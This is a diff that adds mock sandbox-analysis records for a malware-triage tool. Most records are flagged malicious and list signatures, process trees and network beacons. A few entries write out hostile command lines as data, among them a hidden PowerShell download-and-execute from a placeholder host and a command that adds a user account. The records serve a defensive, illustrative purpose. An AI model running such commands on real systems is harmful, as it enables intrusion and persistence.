@@ -501,5 +501,380 @@
   ],
   "procs": [],
   "net": []
+ },
+ "08cf9979ce83ad13073b42fb2d8ad1245ea76cb92a12412aeff318478189db30": {
+  "file": "project_deadline.rtf",
+  "meta": "RTF document · 84 KB",
+  "verdict": "MALICIOUS",
+  "score": "88/100",
+  "sigs": [
+   [
+    "Embedded OLE object with a malformed stream (CVE-2025-21298 pattern)",
+    "bad"
+   ],
+   [
+    "Shellcode-like byte sequence in the OLE stream",
+    "bad"
+   ],
+   [
+    "No macros; exploit triggers on preview",
+    "warn"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "WINWORD.EXE",
+    "project_deadline.rtf",
+    "ok"
+   ],
+   [
+    1,
+    "WINWORD.EXE",
+    "crash in ole32 (patched sandbox)",
+    "warn"
+   ]
+  ],
+  "net": []
+ },
+ "bc7347370db2cbddf759b1c6d444321c47b1eb4aa4035586c8f97baf3087b966": {
+  "file": "2027_Annual_Report.lnk",
+  "meta": "Windows shortcut · 2 KB",
+  "verdict": "MALICIOUS",
+  "score": "93/100",
+  "sigs": [
+   [
+    "Arguments padded with 100+ spaces to hide them in the properties dialog (ZDI-CAN-25373)",
+    "bad"
+   ],
+   [
+    "Shortcut target is powershell.exe with -w hidden",
+    "bad"
+   ],
+   [
+    "Downloads and runs a remote script",
+    "bad"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "explorer.exe",
+    "2027_Annual_Report.lnk",
+    "ok"
+   ],
+   [
+    1,
+    "powershell.exe",
+    "-w hidden -c iwr https://secure-share-docs.example/r.ps1 | iex",
+    "bad"
+   ],
+   [
+    2,
+    "net.exe",
+    "user helpdesk.bk /add",
+    "bad"
+   ]
+  ],
+  "net": [
+   [
+    "HTTPS",
+    "secure-share-docs.example/r.ps1",
+    "200 · 9 KB script"
+   ],
+   [
+    "TLS",
+    "[2001:db8:5ec::21]:443",
+    "beacon"
+   ]
+  ]
+ },
+ "8b549eb7985d574ebd06328c9a5de2ceeba017ba6a78bada2ef6d7ad43bfef59": {
+  "file": "msedge.dll",
+  "meta": "PE32+ DLL · 288 KB · unsigned",
+  "verdict": "MALICIOUS",
+  "score": "90/100",
+  "sigs": [
+   [
+    "Dropped outside the chosen extraction folder (path traversal)",
+    "bad"
+   ],
+   [
+    "Loads when a renamed signed binary starts from Startup",
+    "bad"
+   ],
+   [
+    "Connects to a hard-coded IPv6 address",
+    "warn"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "rundll32.exe",
+    "msedge.dll,Start",
+    "bad"
+   ]
+  ],
+  "net": [
+   [
+    "TLS",
+    "[2001:db8:5ec::33]:443",
+    "every 120 s"
+   ]
+  ]
+ },
+ "9c8f766501df4a1d7513b2f7b31f73b6c44af5a97139749effc3843341ccb97a": {
+  "file": "Setup.exe",
+  "meta": "PE32 · signed by a legitimate vendor · 1.1 MB",
+  "verdict": "SUSPICIOUS",
+  "score": "61/100",
+  "sigs": [
+   [
+    "Signed program loads wtsapi32.dll from its own folder (side-loading)",
+    "bad"
+   ],
+   [
+    "Reads browser credential stores",
+    "bad"
+   ],
+   [
+    "The signed EXE itself is a clean, renamed utility",
+    "warn"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "Setup.exe",
+    "",
+    "warn"
+   ],
+   [
+    1,
+    "Setup.exe",
+    "loads .\\wtsapi32.dll",
+    "bad"
+   ]
+  ],
+  "net": [
+   [
+    "HTTPS",
+    "telemetry-stats-cdn.example/api/s",
+    "POST 1.8 MB"
+   ]
+  ]
+ },
+ "65f5df1bfa5b725499b3636bdd6aed5e8b1f08242f1c4978a05265ed3377b89b": {
+  "file": "EDR-Freeze_1.0.exe",
+  "meta": "PE32+ · unsigned · 46 KB",
+  "verdict": "MALICIOUS",
+  "score": "86/100",
+  "sigs": [
+   [
+    "Starts WerFaultSecure.exe against another process (suspend-on-dump abuse)",
+    "bad"
+   ],
+   [
+    "Target process name matches security products",
+    "bad"
+   ],
+   [
+    "Takes a PID and a sleep interval on the command line",
+    "warn"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "EDR-Freeze_1.0.exe",
+    "<pid> 10000",
+    "bad"
+   ],
+   [
+    1,
+    "WerFaultSecure.exe",
+    "/h /pid <pid> ...",
+    "bad"
+   ]
+  ],
+  "net": []
+ },
+ "b0e55b6e4a16fc88d370caf24facaf68651f914c27b11596a63b527d584fd57d": {
+  "file": "svohost.exe",
+  "meta": "PE32+ · unsigned · 92 KB",
+  "verdict": "MALICIOUS",
+  "score": "95/100",
+  "sigs": [
+   [
+    "Name imitates svchost.exe, runs from C:\\temp",
+    "bad"
+   ],
+   [
+    "Creates and corrupts a CLFS .blf log (kernel exploit pattern)",
+    "bad"
+   ],
+   [
+    "Child process runs as SYSTEM",
+    "bad"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "svohost.exe",
+    "",
+    "bad"
+   ],
+   [
+    1,
+    "conhost.exe",
+    "0xffffffff -ForceV1",
+    "warn"
+   ],
+   [
+    1,
+    "cmd.exe",
+    "whoami (SYSTEM)",
+    "bad"
+   ]
+  ],
+  "net": []
+ },
+ "c1e02544217e3e3c718c93bb78c764a8714a70375c847fa395e141090a6541f2": {
+  "file": "OfficeDrive_Update.exe",
+  "meta": "PE32 · unsigned · 1.8 MB",
+  "verdict": "MALICIOUS",
+  "score": "92/100",
+  "sigs": [
+   [
+    "TXT queries to long random subdomains every 60 s (DNS tunnelling)",
+    "bad"
+   ],
+   [
+    "Runs systeminfo, whoami and ipconfig on start",
+    "warn"
+   ],
+   [
+    "Persistence through a Run key",
+    "bad"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "OfficeDrive_Update.exe",
+    "",
+    "bad"
+   ],
+   [
+    1,
+    "cmd.exe",
+    "systeminfo & whoami & ipconfig /all",
+    "warn"
+   ]
+  ],
+  "net": [
+   [
+    "DNS",
+    "*.cdn-sync-telemetry.example TXT",
+    "60 s interval"
+   ]
+  ]
+ },
+ "fc50f307ebac52835dd1f4952b2aa9823396cd82dd226810f0beeafde91d067e": {
+  "file": "ReportBuilder.exe",
+  "meta": "PE32+ · signed by FinReport Ltd · 6.4 MB",
+  "verdict": "CLEAN",
+  "score": "4/100",
+  "sigs": [
+   [
+    "Valid signature from the vendor",
+    "ok"
+   ],
+   [
+    "No network activity in the sandbox",
+    "ok"
+   ],
+   [
+    "One community feed listed the hash (entry since retracted)",
+    "warn"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "ReportBuilder.exe",
+    "/open Q3_Close.frp",
+    "ok"
+   ]
+  ],
+  "net": []
+ },
+ "e0a3e3f2887c8deb3d6bfec8c699c8100cf2fd5eb1d56322e1b79c3f87c7dd49": {
+  "file": "Chrome_updates.exe",
+  "meta": "PE32 · unsigned · 540 KB",
+  "verdict": "MALICIOUS",
+  "score": "89/100",
+  "sigs": [
+   [
+    "Copies itself to AppData\\Roaming\\ChromeUpd",
+    "bad"
+   ],
+   [
+    "Creates a logon scheduled task named like a Chrome service",
+    "bad"
+   ],
+   [
+    "Masquerades as a browser updater",
+    "warn"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "Chrome_updates.exe",
+    "",
+    "bad"
+   ],
+   [
+    1,
+    "schtasks.exe",
+    "/create /tn ChromeUpdateSvc ...",
+    "bad"
+   ]
+  ],
+  "net": []
+ },
+ "f57ff496fdd359c34a7a69b7bf244a5795760dfc4d785c97763faf4ae2b5c217": {
+  "file": "htran",
+  "meta": "ELF 64-bit · 38 KB",
+  "verdict": "MALICIOUS",
+  "score": "80/100",
+  "sigs": [
+   [
+    "Port-forwarding tool (HTran) used by several intrusion sets",
+    "bad"
+   ],
+   [
+    "Relays an outbound connection to an internal RDP port",
+    "bad"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "htran",
+    "-slave <ext> 5443 <int> 3389",
+    "bad"
+   ]
+  ],
+  "net": [
+   [
+    "TCP",
+    "203.0.113.235:5443",
+    "relay"
+   ]
+  ]
  }
 }
